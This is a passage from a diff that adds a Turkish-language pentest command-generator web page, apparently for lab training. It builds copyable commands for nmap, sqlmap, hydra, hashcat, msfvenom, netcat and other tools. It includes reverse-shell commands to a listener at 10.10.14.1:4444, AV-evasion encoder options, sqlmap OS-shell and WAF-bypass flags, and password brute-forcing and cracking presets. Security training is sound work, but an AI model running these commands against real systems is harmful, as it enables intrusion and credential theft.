+          <option value="asp">asp</option>
+          <option value="aspx">aspx</option>
+          <option value="jsp">jsp</option>
+          <option value="ps1">ps1 (PowerShell)</option>
+        </select>
+      </div>
+      <div class="opt-group">
+        <div class="opt-label">Encoder</div>
+        <select id="msf-encoder" onchange="buildMsf()">
+          <option value="">Encoder yok</option>
+          <option value="x86/shikata_ga_nai">x86/shikata_ga_nai</option>
+          <option value="x64/xor_dynamic">x64/xor_dynamic</option>
+          <option value="cmd/powershell_base64">cmd/powershell_base64</option>
+        </select>
+      </div>
+      <div class="opt-group">
+        <div class="opt-label">Seçenekler</div>
+        <div class="checkbox-group">
+          <label class="checkbox-item"><input type="checkbox" id="msf-badchars" onchange="buildMsf()"><div class="ci-text"><span class="ci-name">Bad Chars Hariç<span class="ci-flag">-b "\x00\x0a\x0d"</span></span></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="msf-iterations" onchange="buildMsf()"><div class="ci-text"><span class="ci-name">Encoder Tekrar<span class="ci-flag">-i 5</span></span><div class="ci-desc">AV atlatma için tekrar sayısı</div></div></label>
+        </div>
+      </div>
+    </div>
+    <div class="output-card">
+      <div class="out-title">▸ Oluşturulan Komut</div>
+      <div class="cmd-display" id="msf-cmd">msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.10.14.1 LPORT=4444 -f exe -o shell.exe</div>
+      <div class="copy-bar"><button class="copy-btn" onclick="copyCmd('msf-cmd',this)">📋 Kopyala</button></div>
+      <div class="presets">
+        <div class="preset-title">Listener Komutu (Metasploit)</div>
+        <div class="cmd-display" id="msf-listener" style="font-size:12px;margin-top:8px">msfconsole -q -x "use exploit/multi/handler; set payload windows/x64/shell_reverse_tcp; set LHOST 10.10.14.1; set LPORT 4444; run"</div>
+        <button class="copy-btn" onclick="copyCmd('msf-listener',this)" style="margin-top:8px">📋 Listener Kopyala</button>
+      </div>
+    </div>
+  </div>
+
+  <!-- JOHN -->
+  <div class="panel" id="panel-john">
+    <div class="options-card">
+      <div class="options-title">⚙ John the Ripper Parametreleri</div>
+      <div class="opt-group"><div class="opt-label">Hash Dosyası</div><input type="text" id="john-file" value="hashes.txt" oninput="buildJohn()"></div>
+      <div class="opt-group">
+        <div class="opt-label">Format</div>
+        <select id="john-format" onchange="buildJohn()">
+          <option value="">Otomatik Tespit</option>
+          <option value="--format=NT">NT (Windows)</option>
+          <option value="--format=md5crypt">md5crypt ($1$)</option>
+          <option value="--format=sha512crypt">sha512crypt ($6$)</option>
+          <option value="--format=bcrypt">bcrypt ($2$)</option>
+          <option value="--format=zip">ZIP Şifre</option>
+          <option value="--format=pdf">PDF Şifre</option>
+          <option value="--format=rar">RAR Şifre</option>
+          <option value="--format=ssh">SSH Private Key</option>
+          <option value="--format=krb5tgs">Kerberoasting (TGS)</option>
+          <option value="--format=netntlmv2">NTLMv2 (Responder)</option>
+        </select>
+      </div>
+      <div class="opt-group">
+        <div class="opt-label">Wordlist</div>
+        <select id="john-wl" onchange="buildJohn()">
+          <option value="/usr/share/wordlists/rockyou.txt">rockyou.txt</option>
+          <option value="/usr/share/seclists/Passwords/Leaked-Databases/rockyou.txt.gz">rockyou.txt.gz</option>
+          <option value="">Varsayılan (incremental)</option>
+        </select>
+      </div>
+      <div class="opt-group">
+        <div class="opt-label">Seçenekler</div>
+        <div class="checkbox-group">
+          <label class="checkbox-item"><input type="checkbox" id="john-rules" onchange="buildJohn()"><div class="ci-text"><span class="ci-name">Kural Uygula<span class="ci-flag">--rules</span></span><div class="ci-desc">Mutasyon kuralları (leet, büyük harf vb.)</div></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="john-show" onchange="buildJohn()"><div class="ci-text"><span class="ci-name">Bulunanları Göster<span class="ci-flag">--show</span></span></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="john-fork" onchange="buildJohn()"><div class="ci-text"><span class="ci-name">Çok Çekirdek<span class="ci-flag">--fork=4</span></span><div class="ci-desc">4 CPU çekirdeği kullan</div></div></label>
+        </div>
+      </div>
+    </div>
+    <div class="output-card">
+      <div class="out-title">▸ Oluşturulan Komut</div>
+      <div class="cmd-display" id="john-cmd">john hashes.txt --wordlist=/usr/share/wordlists/rockyou.txt</div>
+      <div class="copy-bar"><button class="copy-btn" onclick="copyCmd('john-cmd',this)">📋 Kopyala</button></div>
+      <div class="presets">
+        <div class="preset-title">Yardımcı Araçlar</div>
+        <div class="preset-grid">
+          <button class="preset-btn" onclick="setJohnHelper('zip2john')"><strong>zip2john</strong>ZIP → Hash</button>
+          <button class="preset-btn" onclick="setJohnHelper('pdf2john')"><strong>pdf2john</strong>PDF → Hash</button>
+          <button class="preset-btn" onclick="setJohnHelper('ssh2john')"><strong>ssh2john</strong>SSH Key → Hash</button>
+          <button class="preset-btn" onclick="setJohnHelper('rar2john')"><strong>rar2john</strong>RAR → Hash</button>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- HASHCAT -->
+  <div class="panel" id="panel-hashcat">
+    <div class="options-card">
+      <div class="options-title">⚙ Hashcat Parametreleri</div>
+      <div class="opt-group"><div class="opt-label">Hash / Hash Dosyası</div><input type="text" id="hc-hash" value="hashes.txt" oninput="buildHc()"></div>
+      <div class="opt-group">
+        <div class="opt-label">Hash Modu (-m)</div>
+        <select id="hc-mode" onchange="buildHc()">
+          <option value="0">0 - MD5</option>
+          <option value="100">100 - SHA1</option>
+          <option value="1400">1400 - SHA256</option>
+          <option value="1000">1000 - NTLM</option>
+          <option value="3000">3000 - LM</option>
+          <option value="5500">5500 - NTLMv1</option>
+          <option value="5600">5600 - NTLMv2</option>
+          <option value="1800">1800 - sha512crypt ($6$)</option>
+          <option value="500">500 - md5crypt ($1$)</option>
+          <option value="3200">3200 - bcrypt ($2$)</option>
+          <option value="13100">13100 - Kerberoast (TGS)</option>
+          <option value="18200">18200 - AS-REP Roasting</option>
+          <option value="22000">22000 - WPA-PBKDF2-PMKID</option>
+        </select>
+      </div>
+      <div class="opt-group">
+        <div class="opt-label">Saldırı Modu (-a)</div>
+        <select id="hc-attack" onchange="buildHc()">
+          <option value="0">0 - Dictionary (Wordlist)</option>
+          <option value="1">1 - Combination</option>
+          <option value="3">3 - Brute Force (Mask)</option>
+          <option value="6">6 - Hybrid (Wordlist + Mask)</option>
+        </select>
+      </div>
+      <div class="opt-group"><div class="opt-label">Wordlist</div><input type="text" id="hc-wl" value="/usr/share/wordlists/rockyou.txt" oninput="buildHc()"></div>
+      <div class="opt-group">
+        <div class="opt-label">Seçenekler</div>
+        <div class="checkbox-group">
+          <label class="checkbox-item"><input type="checkbox" id="hc-rules" onchange="buildHc()"><div class="ci-text"><span class="ci-name">Kural Dosyası<span class="ci-flag">-r rules/best64.rule</span></span></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="hc-show" onchange="buildHc()"><div class="ci-text"><span class="ci-name">Sonuçları Göster<span class="ci-flag">--show</span></span></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="hc-o" onchange="buildHc()"><div class="ci-text"><span class="ci-name">Çıktıyı Kaydet<span class="ci-flag">-o cracked.txt</span></span></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="hc-force" onchange="buildHc()"><div class="ci-text"><span class="ci-name">Force<span class="ci-flag">--force</span></span><div class="ci-desc">Uyarıları yoksay (VM'de gerekli)</div></div></label>
+        </div>
+      </div>
+    </div>
+    <div class="output-card">
+      <div class="out-title">▸ Oluşturulan Komut</div>
+      <div class="cmd-display" id="hc-cmd">hashcat -m 0 -a 0 hashes.txt /usr/share/wordlists/rockyou.txt</div>
+      <div class="copy-bar"><button class="copy-btn" onclick="copyCmd('hc-cmd',this)">📋 Kopyala</button></div>
+      <div class="presets">
+        <div class="preset-title">Hazır Senaryo</div>
+        <div class="preset-grid">
+          <button class="preset-btn" onclick="applyHcPreset('ntlm')"><strong>NTLM Crack</strong>Windows hash</button>
+          <button class="preset-btn" onclick="applyHcPreset('kerberoast')"><strong>Kerberoast</strong>TGS ticket</button>
+          <button class="preset-btn" onclick="applyHcPreset('wpa')"><strong>WPA2</strong>WiFi handshake</button>
+          <button class="preset-btn" onclick="applyHcPreset('mask')"><strong>Mask Attack</strong>?u?l?l?l?d?d?d</button>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- WPSCAN -->
+  <div class="panel" id="panel-wpscan">
+    <div class="options-card">
+      <div class="options-title">⚙ WPScan Parametreleri</div>
+      <div class="opt-group"><div class="opt-label">Hedef URL</div><input type="text" id="wp-url" value="http://target.com" oninput="buildWp()"></div>
+      <div class="opt-group"><div class="opt-label">API Token (opsiyonel)</div><input type="text" id="wp-token" value="" oninput="buildWp()" placeholder="wpscan.io ücretsiz token"></div>
+      <div class="opt-group">
+        <div class="opt-label">Enumerate</div>
+        <div class="checkbox-group">
+          <label class="checkbox-item"><input type="checkbox" id="wp-u" checked onchange="buildWp()"><div class="ci-text"><span class="ci-name">Kullanıcıları Tara<span class="ci-flag">-e u</span></span></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="wp-p" checked onchange="buildWp()"><div class="ci-text"><span class="ci-name">Plugin Tara<span class="ci-flag">-e p</span></span></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="wp-t" onchange="buildWp()"><div class="ci-text"><span class="ci-name">Tema Tara<span class="ci-flag">-e t</span></span></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="wp-vp" onchange="buildWp()"><div class="ci-text"><span class="ci-name">Sadece Zafiyetli Plugin<span class="ci-flag">-e vp</span></span></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="wp-brute" onchange="buildWp()"><div class="ci-text"><span class="ci-name">Şifre Kırma<span class="ci-flag">-P rockyou.txt</span></span></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="wp-aggr" onchange="buildWp()"><div class="ci-text"><span class="ci-name">Agresif Tarama<span class="ci-flag">--plugins-detection aggressive</span></span></div></label>
+        </div>
+      </div>
+    </div>
+    <div class="output-card">
+      <div class="out-title">▸ Oluşturulan Komut</div>
+      <div class="cmd-display" id="wp-cmd">wpscan --url http://target.com -e u,p</div>
+      <div class="copy-bar"><button class="copy-btn" onclick="copyCmd('wp-cmd',this)">📋 Kopyala</button></div>
+    </div>
+  </div>
+
+  <!-- NETCAT -->
+  <div class="panel" id="panel-netcat">
+    <div class="options-card">
+      <div class="options-title">⚙ Netcat Parametreleri</div>
+      <div class="opt-group">
+        <div class="opt-label">Mod</div>
+        <select id="nc-mode" onchange="buildNc()">
+          <option value="listen">Listen (Dinleyici)</option>
+          <option value="connect">Connect (Bağlan)</option>
+          <option value="transfer_send">Dosya Gönder</option>
+          <option value="transfer_recv">Dosya Al</option>
+          <option value="port_scan">Port Tarama</option>
+          <option value="banner">Banner Grab</option>
+        </select>
+      </div>
+      <div class="opt-group"><div class="opt-label">Host</div><input type="text" id="nc-host" value="10.10.14.1" oninput="buildNc()"></div>
+      <div class="opt-group"><div class="opt-label">Port</div><input type="number" id="nc-port" value="4444" oninput="buildNc()"></div>
+      <div class="opt-group"><div class="opt-label">Dosya (transfer için)</div><input type="text" id="nc-file" value="shell.exe" oninput="buildNc()"></div>
+      <div class="opt-group">
+        <div class="opt-label">Seçenekler</div>
+        <div class="checkbox-group">
+          <label class="checkbox-item"><input type="checkbox" id="nc-v" checked onchange="buildNc()"><div class="ci-text"><span class="ci-name">Verbose<span class="ci-flag">-v</span></span></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="nc-e" onchange="buildNc()"><div class="ci-text"><span class="ci-name">Shell Exec<span class="ci-flag">-e /bin/bash</span></span><div class="ci-desc">Bağlanınca shell aç</div></div></label>
+        </div>
+      </div>
+    </div>
+    <div class="output-card">
+      <div class="out-title">▸ Oluşturulan Komut</div>
+      <div class="cmd-display" id="nc-cmd">nc -lvnp 4444</div>
+      <div class="copy-bar"><button class="copy-btn" onclick="copyCmd('nc-cmd',this)">📋 Kopyala</button></div>
+      <div class="presets">
+        <div class="preset-title">Sık Kullanılan</div>
+        <div class="preset-grid">
+          <button class="preset-btn" onclick="setNcCmd('nc -lvnp 4444')"><strong>Listener</strong>Reverse shell bekle</button>
+          <button class="preset-btn" onclick="setNcCmd('nc -e /bin/bash 10.10.14.1 4444')"><strong>Reverse Shell</strong>Linux'tan bağlan</button>
+          <button class="preset-btn" onclick="setNcCmd('nc -zv target.com 1-1000')"><strong>Port Scan</strong>1-1000 tarama</button>
+          <button class="preset-btn" onclick="setNcCmd('nc -w 3 target.com 80')"><strong>Banner Grab</strong>Port 80 banner</button>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- CURL -->
+  <div class="panel" id="panel-curl">
+    <div class="options-card">
+      <div class="options-title">⚙ cURL Parametreleri</div>
+      <div class="opt-group"><div class="opt-label">URL</div><input type="text" id="curl-url" value="https://target.com/api/users" oninput="buildCurl()"></div>
+      <div class="opt-group">
+        <div class="opt-label">HTTP Metodu</div>
+        <select id="curl-method" onchange="buildCurl()">
+          <option value="GET">GET</option>
+          <option value="POST">POST</option>
+          <option value="PUT">PUT</option>
+          <option value="DELETE">DELETE</option>
+          <option value="PATCH">PATCH</option>
+          <option value="OPTIONS">OPTIONS</option>
+          <option value="HEAD">HEAD</option>
+        </select>
+      </div>
+      <div class="opt-group"><div class="opt-label">Data / Body</div><input type="text" id="curl-data" value="" oninput="buildCurl()" placeholder='{"user":"admin","pass":"123"}'></div>
+      <div class="opt-group"><div class="opt-label">Header Ekle</div><input type="text" id="curl-header" value="" oninput="buildCurl()" placeholder='Authorization: Bearer TOKEN'></div>
+      <div class="opt-group"><div class="opt-label">Cookie</div><input type="text" id="curl-cookie" value="" oninput="buildCurl()" placeholder="session=abc123"></div>
+      <div class="opt-group">
+        <div class="opt-label">Seçenekler</div>
+        <div class="checkbox-group">
+          <label class="checkbox-item"><input type="checkbox" id="curl-k" onchange="buildCurl()"><div class="ci-text"><span class="ci-name">SSL Atla<span class="ci-flag">-k</span></span></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="curl-v" onchange="buildCurl()"><div class="ci-text"><span class="ci-name">Verbose<span class="ci-flag">-v</span></span></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="curl-I" onchange="buildCurl()"><div class="ci-text"><span class="ci-name">Sadece Header<span class="ci-flag">-I</span></span></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="curl-json" onchange="buildCurl()"><div class="ci-text"><span class="ci-name">JSON Content-Type<span class="ci-flag">-H Content-Type:application/json</span></span></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="curl-proxy" onchange="buildCurl()"><div class="ci-text"><span class="ci-name">Burp Proxy<span class="ci-flag">--proxy 127.0.0.1:8080</span></span></div></label>
+          <label class="checkbox-item"><input type="checkbox" id="curl-L" checked onchange="buildCurl()"><div class="ci-text"><span class="ci-name">Redirect Takip<span class="ci-flag">-L</span></span></div></label>
+        </div>
+      </div>
+    </div>
+    <div class="output-card">
+      <div class="out-title">▸ Oluşturulan Komut</div>
+      <div class="cmd-display" id="curl-cmd">curl -L https://target.com/api/users</div>
+      <div class="copy-bar"><button class="copy-btn" onclick="copyCmd('curl-cmd',this)">📋 Kopyala</button></div>
+      <div class="presets">
+        <div class="preset-title">Hazır Senaryo</div>
+        <div class="preset-grid">
+          <button class="preset-btn" onclick="setCurlCmd('curl -I https://target.com')"><strong>Header Check</strong>Response headers</button>
+          <button class="preset-btn" onclick="setCurlCmd('curl -k -v https://target.com 2>&1 | grep -i ssl')"><strong>SSL Bilgi</strong>Sertifika detayı</button>
+          <button class="preset-btn" onclick="setCurlCmd(`curl -X POST https://target.com/login -d 'user=admin&pass=admin' -L -v`)"><strong>Login Test</strong>POST form</button>
+          <button class="preset-btn" onclick="setCurlCmd(`curl -H 'Authorization: Bearer TOKEN' https://target.com/api/users -v`)"><strong>API Auth</strong>Bearer token</button>
+        </div>
+      </div>
+    </div>
+  </div>
+
+</div>
+
+<script>
+'use strict';
+
+function switchTool(name, btn) {
+  document.querySelectorAll('.tool-tab').forEach(t => t.classList.remove('active'));
+  document.querySelectorAll('.panel').forEach(p => p.classList.remove('active'));
+  btn.classList.add('active');
+  document.getElementById('panel-' + name).classList.add('active');
+}
+
+function copyCmd(id, btn, mode) {
+  var text = document.getElementById(id).textContent;
+  navigator.clipboard.writeText(text);
+  var orig = btn.textContent;
+  btn.textContent = '✓ Kopyalandı!';
+  btn.classList.add('copied');
+  setTimeout(function() { btn.textContent = orig; btn.classList.remove('copied'); }, 1500);
+}
+
+function setExplain(tableId, rows) {
+  var t = document.getElementById(tableId);
+  if (!t) return;
+  t.innerHTML = rows.map(function(r) {
+    return '<tr><td>' + r[0] + '</td><td>' + r[1] + '</td></tr>';
+  }).join('');
+}
+
+// ===== NMAP =====
+function buildNmap() {
+  var target = document.getElementById('nmap-target').value || '192.168.1.1';
+  var ports = document.getElementById('nmap-ports').value || '1-1000';
+  var timing = document.getElementById('nmap-timing').value;
+  var flags = [];
+  var explain = [];
+
+  if (document.getElementById('nmap-a').checked) {
+    flags.push('-A'); explain.push(['-A', 'OS tespiti + versiyon + script + traceroute']);
+  } else {
+    if (document.getElementById('nmap-sv').checked) { flags.push('-sV'); explain.push(['-sV', 'Servis versiyonunu tespit et']); }
+    if (document.getElementById('nmap-sc').checked) { flags.push('-sC'); explain.push(['-sC', 'Default NSE scriptlerini çalıştır']); }
+    if (document.getElementById('nmap-o').checked) { flags.push('-O'); explain.push(['-O', 'İşletim sistemi tahmin et (root gerekir)']); }
+  }
+  if (document.getElementById('nmap-su').checked) { flags.push('-sU'); explain.push(['-sU', 'UDP portlarını tara']); }
+  if (document.getElementById('nmap-pn').checked) { flags.push('-Pn'); explain.push(['-Pn', 'Ping atmadan tara (ICMP engeli varsa)']); }
+  if (document.getElementById('nmap-v').checked) { flags.push('-v'); explain.push(['-v', 'Verbose - ayrıntılı çıktı']); }
+  if (timing) { flags.push(timing); explain.push([timing, 'Tarama hız ayarı (T0=yavaş, T5=çılgın)']); }
+  flags.push('-p ' + ports);
+  explain.push(['-p ' + ports, 'Taranacak port aralığı']);
+  if (document.getElementById('nmap-vuln').checked) { flags.push('--script vuln'); explain.push(['--script vuln', 'Bilinen zafiyetleri NSE ile tara']); }
+  if (document.getElementById('nmap-oN').checked) { flags.push('-oN nmap_output.txt'); explain.push(['-oN', 'Sonuçları normal formatta kaydet']); }
+
+  document.getElementById('nmap-cmd').textContent = 'nmap ' + flags.join(' ') + ' ' + target;
+  setExplain('nmap-explain', explain);
+}
+
+function applyNmapPreset(p) {
+  var t = document.getElementById('nmap-target');
+  var ports = document.getElementById('nmap-ports');
+  var svCb = document.getElementById('nmap-sv');
+  var scCb = document.getElementById('nmap-sc');
+  var oCb = document.getElementById('nmap-o');
+  var aCb = document.getElementById('nmap-a');
+  var vulnCb = document.getElementById('nmap-vuln');
+  var pnCb = document.getElementById('nmap-pn');
+  [svCb,scCb,oCb,aCb,vulnCb,pnCb].forEach(function(c){c.checked=false;});
+  if (p === 'recon') { ports.value='1-65535'; svCb.checked=true; document.getElementById('nmap-timing').value='-T4'; document.getElementById('nmap-cmd').textContent='nmap -T4 -sn '+t.value+' (host discovery)\nnmap -T4 -sV -p 1-65535 '+t.value; }
+  else if (p === 'full') { ports.value='1-65535'; svCb.checked=true; scCb.checked=true; oCb.checked=true; }
+  else if (p === 'stealth') { document.getElementById('nmap-timing').value='-T1'; pnCb.checked=true; svCb.checked=true; ports.value='80,443,22,21,25,3389'; }
+  else if (p === 'web') { ports.value='80,443,8080,8443,8888,3000'; svCb.checked=true; scCb.checked=true; }
+  else if (p === 'vuln') { ports.value='1-1000'; svCb.checked=true; vulnCb.checked=true; }
+  else if (p === 'smb') { ports.value='135,139,445'; scCb.checked=true; document.getElementById('nmap-cmd').textContent='nmap -p 135,139,445 --script smb-vuln* '+t.value; return; }
+  buildNmap();
+}
+
+// ===== SQLMAP =====
+function buildSql() {
+  var url = document.getElementById('sql-url').value;
+  var param = document.getElementById('sql-param').value;
+  var risk = document.getElementById('sql-risk').value;
+  var level = document.getElementById('sql-level').value;
+  var db = document.getElementById('sql-db').value;
+  var flags = ['-u "' + url + '"'];
+  var explain = [['-u', 'Hedef URL']];
+
+  if (param) { flags.push('-p ' + param); explain.push(['-p', 'Test edilecek parametre']); }
+  if (risk !== '1') { flags.push('--risk=' + risk); explain.push(['--risk', 'Saldırı riski (1-3)']); }
+  if (level !== '1') { flags.push('--level=' + level); explain.push(['--level', 'Test derinliği (1-5)']); }
+  if (db) { flags.push('-D ' + db); explain.push(['-D', 'Hedef veritabanı']); }
+  if (document.getElementById('sql-dbs').checked) { flags.push('--dbs'); explain.push(['--dbs', 'Tüm veritabanı isimlerini listele']); }
+  if (document.getElementById('sql-dump').checked) { flags.push('--dump'); explain.push(['--dump', 'Tablodaki verileri dışa aktar']); }
+  if (document.getElementById('sql-batch').checked) { flags.push('--batch'); explain.push(['--batch', 'Tüm sorulara otomatik evet']); }
+  if (document.getElementById('sql-random-agent').checked) { flags.push('--random-agent'); explain.push(['--random-agent', 'Rastgele User-Agent (WAF bypass)']); }
+  if (document.getElementById('sql-tamper').checked) { flags.push('--tamper=space2comment'); explain.push(['--tamper', 'Payload dönüştürücü (WAF bypass)']); }
+  if (document.getElementById('sql-forms').checked) { flags.push('--forms'); explain.push(['--forms', 'Sayfadaki formları otomatik tara']); }
+  if (document.getElementById('sql-os-shell').checked) { flags.push('--os-shell'); explain.push(['--os-shell', 'OS komut satırı erişimi dene']); }
+
+  document.getElementById('sql-cmd').textContent = 'sqlmap ' + flags.join(' ');
+  setExplain('sql-explain', explain);
+}
+
+function applySqlPreset(p) {
+  if (p === 'basic') { document.getElementById('sql-dbs').checked=true; document.getElementById('sql-dump').checked=false; document.getElementById('sql-tamper').checked=false; }
+  else if (p === 'dump') { document.getElementById('sql-dbs').checked=true; document.getElementById('sql-dump').checked=true; document.getElementById('sql-risk').value='2'; document.getElementById('sql-level').value='3'; }
+  else if (p === 'waf') { document.getElementById('sql-tamper').checked=true; document.getElementById('sql-random-agent').checked=true; document.getElementById('sql-risk').value='2'; }
+  else if (p === 'blind') { document.getElementById('sql-url').value='http://target.com/page.php?id=1'; document.getElementById('sql-level').value='5'; document.getElementById('sql-risk').value='3'; }
+  buildSql();
+}
+
+// ===== GOBUSTER =====
+function buildGob() {
+  var mode = document.getElementById('gob-mode').value;
+  var url = document.getElementById('gob-url').value;
+  var wlSel = document.getElementById('gob-wordlist').value;
+  var wl = wlSel === 'custom' ? document.getElementById('gob-custom-wl').value : wlSel;
+  document.getElementById('gob-custom-wl').style.display = wlSel === 'custom' ? 'block' : 'none';
+  var ext = document.getElementById('gob-ext').value;
+  var threads = document.getElementById('gob-threads').value;
+  var flags = [mode, '-u', url, '-w', wl];
+  var explain = [['dir/dns/vhost', 'Tarama modu'],['-u', 'Hedef URL'],['-w', 'Wordlist dosyası']];
+
+  if (mode === 'dir') {
+    if (document.getElementById('gob-x').checked && ext) { flags.push('-x', ext); explain.push(['-x', 'Denenecek dosya uzantıları']); }
+  }
+  flags.push('-t', threads);
+  explain.push(['-t', 'Paralel thread sayısı']);
+  if (document.getElementById('gob-k').checked) { flags.push('-k'); explain.push(['-k', 'SSL sertifika doğrulamasını atla']); }
+  if (document.getElementById('gob-s').checked) { flags.push('-s', '200,301,302'); explain.push(['-s', 'Gösterilecek HTTP durum kodları']); }
+  if (document.getElementById('gob-o').checked) { flags.push('-o', 'gobuster.txt'); explain.push(['-o', 'Sonuçları dosyaya kaydet']); }
+
+  document.getElementById('gob-cmd').textContent = 'gobuster ' + flags.join(' ');
+  setExplain('gob-explain', explain);
+}
+
+function applyGobPreset(p) {
+  if (p === 'fast') { document.getElementById('gob-mode').value='dir'; document.getElementById('gob-wordlist').value='/usr/share/wordlists/dirb/common.txt'; document.getElementById('gob-threads').value='50'; }
+  else if (p === 'full') { document.getElementById('gob-mode').value='dir'; document.getElementById('gob-wordlist').value='/usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt'; document.getElementById('gob-threads').value='100'; document.getElementById('gob-ext').value='php,html,js,txt,bak,zip,old'; }
+  else if (p === 'dns') { document.getElementById('gob-mode').value='dns'; document.getElementById('gob-wordlist').value='/usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt'; }
+  else if (p === 'php') { document.getElementById('gob-ext').value='php,php5,php7,phtml,bak'; document.getElementById('gob-threads').value='60'; }
+  buildGob();
+}
+
+// ===== HYDRA =====
+function buildHyd() {
+  var target = document.getElementById('hyd-target').value;
+  var service = document.getElementById('hyd-service').value;
+  var user = document.getElementById('hyd-user').value;
+  var passSel = document.getElementById('hyd-passlist').value;
+  var pass = passSel === 'custom' ? document.getElementById('hyd-custom-pass').value : passSel;
+  document.getElementById('hyd-custom-pass').style.display = passSel === 'custom' ? 'block' : 'none';
+  var threads = document.getElementById('hyd-threads').value;
+  var flags = [];
+  var explain = [];
+
+  var userFlag = user.startsWith('-L') ? user : (user.includes(',') ? '-L ' + user : '-l ' + user);
+  flags.push(userFlag); explain.push([userFlag.split(' ')[0], 'Kullanıcı adı (-l) veya liste (-L)']);
+  flags.push('-P ' + pass); explain.push(['-P', 'Şifre listesi']);
+  flags.push(target); explain.push(['[hedef]', 'Hedef IP veya domain']);
+  flags.push(service); explain.push(['[servis]', 'Brute force yapılacak protokol']);
+  flags.push('-t ' + threads); explain.push(['-t', 'Paralel thread sayısı']);
+  if (document.getElementById('hyd-v').checked) { flags.push('-v'); explain.push(['-v', 'Verbose - denemeleri göster']); }
+  if (document.getElementById('hyd-V').checked) { flags.push('-V'); explain.push(['-V', 'Her denemeyi göster']); }
+  if (document.getElementById('hyd-f').checked) { flags.push('-f'); explain.push(['-f', 'Geçerli şifre bulununca dur']); }
+  if (document.getElementById('hyd-o').checked) { flags.push('-o hydra.txt'); explain.push(['-o', 'Sonuçları kaydet']); }
+
+  document.getElementById('hyd-cmd').textContent = 'hydra ' + flags.join(' ');
+  setExplain('hyd-explain', explain);
+}
+
+function applyHydPreset(p) {
+  if (p === 'ssh') { document.getElementById('hyd-service').value='ssh'; document.getElementById('hyd-user').value='admin'; }
+  else if (p === 'ftp') { document.getElementById('hyd-service').value='ftp'; document.getElementById('hyd-user').value='anonymous'; }
+  else if (p === 'web') { document.getElementById('hyd-service').value='http-post-form'; document.getElementById('hyd-cmd').textContent='hydra -l admin -P /usr/share/wordlists/rockyou.txt target.com http-post-form "/login:username=^USER^&password=^PASS^:Invalid credentials" -v -f'; return; }
+  else if (p === 'smb') { document.getElementById('hyd-service').value='smb'; }
+  buildHyd();
+}
+
+// ===== NIKTO =====
+function buildNik() {
+  var target = document.getElementById('nik-target').value;
+  var port = document.getElementById('nik-port').value;
+  var flags = ['-h', target];
+  var explain = [['-h', 'Hedef URL veya IP']];
+  if (port) { flags.push('-p', port); explain.push(['-p', 'Hedef port']); }
+  if (document.getElementById('nik-ssl').checked) { flags.push('-ssl'); explain.push(['-ssl', 'HTTPS/SSL ile bağlan']); }
+  if (document.getElementById('nik-o').checked) { flags.push('-o nikto.html -Format html'); explain.push(['-o', 'HTML formatında rapor kaydet']); }
+  if (document.getElementById('nik-evasion').checked) { flags.push('-evasion 1'); explain.push(['-evasion', 'URL encoding ile IDS atlatma']); }
+  if (document.getElementById('nik-tuning').checked) { flags.push('-Tuning 9'); explain.push(['-Tuning 9', 'SQL injection ve XSS test modülü']); }
+  if (document.getElementById('nik-timeout').checked) { flags.push('-timeout 30'); explain.push(['-timeout', 'Bağlantı zaman aşımı (saniye)']); }
+  document.getElementById('nik-cmd').textContent = 'nikto ' + flags.join(' ');
+  setExplain('nik-explain', explain);
+}
+
+// ===== FFUF =====
+function buildFfuf() {
+  var url = document.getElementById('ffuf-url').value;
+  var wl = document.getElementById('ffuf-wl').value;
+  var ext = document.getElementById('ffuf-ext').value;
+  var threads = document.getElementById('ffuf-threads').value;
+  var fc = document.getElementById('ffuf-fc').value;
+  var flags = ['-w', wl, '-u', url];
+  var explain = [['-w', 'Wordlist dosyası'],['-u', 'Hedef URL (FUZZ keyword ile)']];
+  if (ext) { flags.push('-e', ext); explain.push(['-e', 'Denenecek uzantılar']); }
+  flags.push('-t', threads); explain.push(['-t', 'Thread sayısı']);
+  if (fc) { flags.push(fc); explain.push([fc.split(' ')[0], 'Durum kodu filtresi']); }
+  if (document.getElementById('ffuf-o').checked) { flags.push('-o ffuf.json -of json'); explain.push(['-o', 'JSON formatında çıktı kaydet']); }
+  if (document.getElementById('ffuf-recursion').checked) { flags.push('-recursion'); explain.push(['-recursion', 'Bulunan dizinlerde tekrar tara']); }
+  if (document.getElementById('ffuf-rate').checked) { flags.push('-rate 100'); explain.push(['-rate', 'Saniyede max 100 istek']); }
+  document.getElementById('ffuf-cmd').textContent = 'ffuf ' + flags.join(' ');
+  setExplain('ffuf-explain', explain);
+}
+
+// ===== MSFVENOM =====
+function buildMsf() {
+  var lhost = document.getElementById('msf-lhost').value;
+  var lport = document.getElementById('msf-lport').value;
+  var payload = document.getElementById('msf-payload').value;
+  var fmt = document.getElementById('msf-format').value;
+  var encoder = document.getElementById('msf-encoder').value;
+  var ext = {exe:'exe',elf:'',raw:'bin',py:'py',php:'php',asp:'asp',aspx:'aspx',jsp:'jsp',ps1:'ps1'};
+  var outfile = 'shell.' + (ext[fmt] || fmt);
+  var cmd = 'msfvenom -p ' + payload + ' LHOST=' + lhost + ' LPORT=' + lport;
+  if (encoder) cmd += ' -e ' + encoder;
+  if (document.getElementById('msf-iterations').checked) cmd += ' -i 5';
+  if (document.getElementById('msf-badchars').checked) cmd += ' -b "\\x00\\x0a\\x0d"';
+  cmd += ' -f ' + fmt + ' -o ' + outfile;
+  document.getElementById('msf-cmd').textContent = cmd;
